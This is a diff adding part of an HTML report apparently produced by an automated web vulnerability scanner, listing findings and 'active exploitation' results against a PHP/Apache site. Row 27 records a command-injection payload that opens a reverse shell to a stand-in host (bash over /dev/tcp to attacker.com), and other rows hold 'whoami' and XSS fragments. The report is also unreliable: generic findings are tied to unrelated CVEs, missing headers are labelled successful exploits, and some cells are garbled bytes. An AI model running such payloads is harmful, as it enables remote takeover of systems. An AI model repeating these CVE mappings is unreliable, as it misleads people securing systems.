+                <td>CVE-2023-22374, CVE-2023-0266</td>
+            </tr>
+        
+            <tr>
+                <td>28</td>
+                <td>SQL Injection vulnerability</td>
+                <td><span class='High'>High</span></td>
+                <td>select name="</td>
+                <td>CVE-2023-20198, CVE-2023-20197</td>
+            </tr>
+        
+            <tr>
+                <td>29</td>
+                <td>Cross-site Scripting (XSS) vulnerability</td>
+                <td><span class='High'>High</span></td>
+                <td><body onload=</td>
+                <td>CVE-2023-23529, CVE-2023-27898</td>
+            </tr>
+        
+            <tr>
+                <td>30</td>
+                <td>Server-Side Request Forgery vulnerability</td>
+                <td><span class='High'>High</span></td>
+                <td>http://www.w3.org/TR/1999/REC-html401-19991224/loo</td>
+                <td>CVE-2023-35945, CVE-2023-27997</td>
+            </tr>
+        
+            <tr>
+                <td>31</td>
+                <td>Version Disclosure</td>
+                <td><span class='Low'>Low</span></td>
+                <td>Software version found: Version: 2.1.19</td>
+                <td>CVE-2023-28635</td>
+            </tr>
+        
+            <tr>
+                <td>32</td>
+                <td>Local File Inclusion vulnerability</td>
+                <td><span class='High'>High</span></td>
+                <td>/etc</td>
+                <td>CVE-2023-25690, CVE-2023-27163</td>
+            </tr>
+        
+            <tr>
+                <td>33</td>
+                <td>Server-Side Request Forgery vulnerability</td>
+                <td><span class='High'>High</span></td>
+                <td>http://www.php.net/"><img</td>
+                <td>CVE-2023-35945, CVE-2023-27997</td>
+            </tr>
+        
+            <tr>
+                <td>34</td>
+                <td>Version Disclosure</td>
+                <td><span class='Low'>Low</span></td>
+                <td>Software version found: Version 5.2.4</td>
+                <td>CVE-2023-28635</td>
+            </tr>
+        
+        </table>
+
+        <h2>Active Exploitation Results</h2>
+        <table>
+            <tr><th>#</th><th>Type</th><th>Exploit Result</th><th>Severity</th><th>Details</th><th>CVEs</th></tr>
+    
+            <tr>
+                <td>1</td>
+                <td>Default Credentials</td>
+                <td>Exploit attempted, default credentials did not work</td>
+                <td><span class='Critical'>Critical</span></td>
+                <td>Default credentials found: admin:admin</td>
+                <td>CVE-2023-28633</td>
+            </tr>
+        
+            <tr>
+                <td>2</td>
+                <td>Sensitive File Exposure</td>
+                <td>Exploit successful: Able to access /phpinfo.php, content length 1289</td>
+                <td><span class='High'>High</span></td>
+                <td>Sensitive file found: /phpinfo.php</td>
+                <td>CVE-2023-28634</td>
+            </tr>
+        
+            <tr>
+                <td>3</td>
+                <td>Missing Security Header: Strict-Transport-Security</td>
+                <td>Exploit successful: Strict-Transport-Security header is missing</td>
+                <td><span class='High'>High</span></td>
+                <td>The Strict-Transport-Security header is not set</td>
+                <td>CVE-2023-28625</td>
+            </tr>
+        
+            <tr>
+                <td>4</td>
+                <td>Missing Security Header: Content-Security-Policy</td>
+                <td>Exploit successful: Content-Security-Policy header is missing</td>
+                <td><span class='High'>High</span></td>
+                <td>The Content-Security-Policy header is not set</td>
+                <td>CVE-2023-27535</td>
+            </tr>
+        
+            <tr>
+                <td>5</td>
+                <td>Missing Security Header: X-Frame-Options</td>
+                <td>Exploit successful: X-Frame-Options header is missing</td>
+                <td><span class='Medium'>Medium</span></td>
+                <td>The X-Frame-Options header is not set</td>
+                <td>CVE-2023-28626</td>
+            </tr>
+        
+            <tr>
+                <td>6</td>
+                <td>Missing Security Header: X-Content-Type-Options</td>
+                <td>Exploit successful: X-Content-Type-Options header is missing</td>
+                <td><span class='Medium'>Medium</span></td>
+                <td>The X-Content-Type-Options header is not set</td>
+                <td>CVE-2023-28627</td>
+            </tr>
+        
+            <tr>
+                <td>7</td>
+                <td>Missing Security Header: X-XSS-Protection</td>
+                <td>Exploit successful: X-XSS-Protection header is missing</td>
+                <td><span class='Medium'>Medium</span></td>
+                <td>The X-XSS-Protection header is not set</td>
+                <td>CVE-2023-28628</td>
+            </tr>
+        
+            <tr>
+                <td>8</td>
+                <td>Information Disclosure</td>
+                <td>Exploit attempted, no sensitive info found</td>
+                <td><span class='Low'>Low</span></td>
+                <td>Server header reveals: Apache/2.2.8 (Ubuntu) DAV/2</td>
+                <td>CVE-2023-28629</td>
+            </tr>
+        
+            <tr>
+                <td>9</td>
+                <td>Command Injection vulnerability</td>
+                <td>RL Exploit successful: Command output detected with payload: && whoami</td>
+                <td><span class='Critical'>Critical</span></td>
+                <td>;</td>
+                <td>CVE-2023-22374, CVE-2023-0266</td>
+            </tr>
+        
+            <tr>
+                <td>10</td>
+                <td>Server-Side Request Forgery vulnerability</td>
+                <td>No exploit implemented for this type.</td>
+                <td><span class='High'>High</span></td>
+                <td>http://www.w3.org/TR/xhtml1/DTD/xhtml1-strict.dtd"</td>
+                <td>CVE-2023-35945, CVE-2023-27997</td>
+            </tr>
+        
+            <tr>
+                <td>11</td>
+                <td>SSL/TLS Not Available</td>
+                <td>No exploit implemented for this type.</td>
+                <td><span class='High'>High</span></td>
+                <td>Server does not support HTTPS or SSL/TLS is misconfigured</td>
+                <td>CVE-2023-23458</td>
+            </tr>
+        
+            <tr>
+                <td>12</td>
+                <td>Server-Side Request Forgery vulnerability</td>
+                <td>No exploit implemented for this type.</td>
+                <td><span class='High'>High</span></td>
+                <td>http://www.w3.org/TR/xhtml1/DTD/xhtml1-transitiona</td>
+                <td>CVE-2023-35945, CVE-2023-27997</td>
+            </tr>
+        
+            <tr>
+                <td>13</td>
+                <td>SQL Injection vulnerability</td>
+                <td>RL Exploit attempted, no error detected with any payload</td>
+                <td><span class='High'>High</span></td>
+                <td>'���<����O�_���� ���`����>�:����8+	ph��	��I�n</td>
+                <td>CVE-2023-20198, CVE-2023-20197</td>
+            </tr>
+        
+            <tr>
+                <td>14</td>
+                <td>Cross-site Scripting (XSS) vulnerability</td>
+                <td>RL Exploit attempted, payloads not reflected</td>
+                <td><span class='High'>High</span></td>
+                <td><tʤfm���cL���t٢����4� 9��n�#�nN���_��A����|Rޢ�M</td>
+                <td>CVE-2023-23529, CVE-2023-27898</td>
+            </tr>
+        
+            <tr>
+                <td>15</td>
+                <td>Server-Side Request Forgery vulnerability</td>
+                <td>No exploit implemented for this type.</td>
+                <td><span class='High'>High</span></td>
+                <td>http://www.apachefriends.org/en/xampp.html)</td>
+                <td>CVE-2023-35945, CVE-2023-27997</td>
+            </tr>
+        
+            <tr>
+                <td>16</td>
+                <td>SQL Injection vulnerability</td>
+                <td>RL Exploit attempted, no error detected with any payload</td>
+                <td><span class='High'>High</span></td>
+                <td>exec/.'</td>
+                <td>CVE-2023-20198, CVE-2023-20197</td>
+            </tr>
+        
+            <tr>
+                <td>17</td>
+                <td>Cross-site Scripting (XSS) vulnerability</td>
+                <td>RL Exploit attempted, payloads not reflected</td>
+                <td><span class='High'>High</span></td>
+                <td><ul><li onclick=</td>
+                <td>CVE-2023-23529, CVE-2023-27898</td>
+            </tr>
+        
+            <tr>
+                <td>18</td>
+                <td>Local File Inclusion vulnerability</td>
+                <td>Exploit attempted, no sensitive file contents detected with any payload</td>
+                <td><span class='High'>High</span></td>
+                <td>N/A</td>
+                <td>CVE-2023-25690, CVE-2023-27163</td>
+            </tr>
+        
+            <tr>
+                <td>19</td>
+                <td>Remote File Inclusion vulnerability</td>
+                <td>Exploit attempted, no remote file inclusion detected with any payload</td>
+                <td><span class='Critical'>Critical</span></td>
+                <td>N/A</td>
+                <td>CVE-2023-27163, CVE-2023-25690</td>
+            </tr>
+        
+            <tr>
+                <td>20</td>
+                <td>JWT Token Exposure</td>
+                <td>JWT exploitation not implemented.</td>
+                <td><span class='Critical'>Critical</span></td>
+                <td>N/A</td>
+                <td>CVE-2023-52425</td>
+            </tr>
+        
+            <tr>
+                <td>21</td>
+                <td>API Key Exposure</td>
+                <td>API Key exploitation not implemented.</td>
+                <td><span class='Critical'>Critical</span></td>
+                <td>N/A</td>
+                <td>CVE-2023-44487</td>
+            </tr>
+        
+            <tr>
+                <td>22</td>
+                <td>CORS Misconfiguration</td>
+                <td>CORS exploitation not implemented.</td>
+                <td><span class='High'>High</span></td>
+                <td>N/A</td>
+                <td>CVE-2023-45857</td>
+            </tr>
+        
+            <tr>
+                <td>23</td>
+                <td>Information Disclosure</td>
+                <td>Exploit attempted, no sensitive info found</td>
+                <td><span class='Medium'>Medium</span></td>
+                <td>Debug/Error information exposed</td>
+                <td>CVE-2023-28636</td>
+            </tr>
+        
+            <tr>
+                <td>24</td>
+                <td>SQL Injection vulnerability</td>
+                <td>RL Exploit attempted, no error detected with any payload</td>
+                <td><span class='High'>High</span></td>
+                <td>N/A</td>
+                <td>CVE-2023-20198, CVE-2023-20197</td>
+            </tr>
+        
+            <tr>
+                <td>25</td>
+                <td>Cross-site Scripting (XSS) vulnerability</td>
+                <td>RL Exploit attempted, payloads not reflected</td>
+                <td><span class='High'>High</span></td>
+                <td>N/A</td>
+                <td>CVE-2023-23529, CVE-2023-27898</td>
+            </tr>
+        
+            <tr>
+                <td>26</td>
+                <td>Server-Side Request Forgery vulnerability</td>
+                <td>No exploit implemented for this type.</td>
+                <td><span class='High'>High</span></td>
+                <td>N/A</td>
+                <td>CVE-2023-35945, CVE-2023-27997</td>
+            </tr>
+        
+            <tr>
+                <td>27</td>
+                <td>Command Injection vulnerability</td>
+                <td>RL Exploit successful: Command output detected with payload: && bash -i >& /dev/tcp/attacker.com/4444 0>&1</td>
+                <td><span class='Critical'>Critical</span></td>
+                <td>|</td>
+                <td>CVE-2023-22374, CVE-2023-0266</td>
+            </tr>
+        
+            <tr>
+                <td>28</td>
+                <td>SQL Injection vulnerability</td>
+                <td>RL Exploit attempted, no error detected with any payload</td>
+                <td><span class='High'>High</span></td>
+                <td>select name="</td>
+                <td>CVE-2023-20198, CVE-2023-20197</td>
+            </tr>
+        
+            <tr>
+                <td>29</td>
+                <td>Cross-site Scripting (XSS) vulnerability</td>
+                <td>RL Exploit attempted, payloads not reflected</td>
+                <td><span class='High'>High</span></td>
+                <td><body onload=</td>
+                <td>CVE-2023-23529, CVE-2023-27898</td>
+            </tr>
+        
+            <tr>
+                <td>30</td>
+                <td>Server-Side Request Forgery vulnerability</td>
+                <td>No exploit implemented for this type.</td>
+                <td><span class='High'>High</span></td>
+                <td>http://www.w3.org/TR/1999/REC-html401-19991224/loo</td>
+                <td>CVE-2023-35945, CVE-2023-27997</td>
+            </tr>
+        
+            <tr>
+                <td>31</td>
+                <td>Version Disclosure</td>
+                <td>No exploit implemented for this type.</td>
+                <td><span class='Low'>Low</span></td>
+                <td>Software version found: Version: 2.1.19</td>
+                <td>CVE-2023-28635</td>
+            </tr>
+        
+            <tr>
+                <td>32</td>
+                <td>Local File Inclusion vulnerability</td>
+                <td>Exploit attempted, no sensitive file contents detected with any payload</td>
+                <td><span class='High'>High</span></td>
+                <td>/etc</td>
+                <td>CVE-2023-25690, CVE-2023-27163</td>
+            </tr>
+        
+            <tr>
+                <td>33</td>
+                <td>Server-Side Request Forgery vulnerability</td>
+                <td>No exploit implemented for this type.</td>
+                <td><span class='High'>High</span></td>
+                <td>http://www.php.net/"><img</td>
+                <td>CVE-2023-35945, CVE-2023-27997</td>
+            </tr>
+        
+            <tr>
+                <td>34</td>
+                <td>Version Disclosure</td>
+                <td>No exploit implemented for this type.</td>
+                <td><span class='Low'>Low</span></td>
+                <td>Software version found: Version 5.2.4</td>
+                <td>CVE-2023-28635</td>
+            </tr>
+        
+        </table>
+    </body></html>
+    
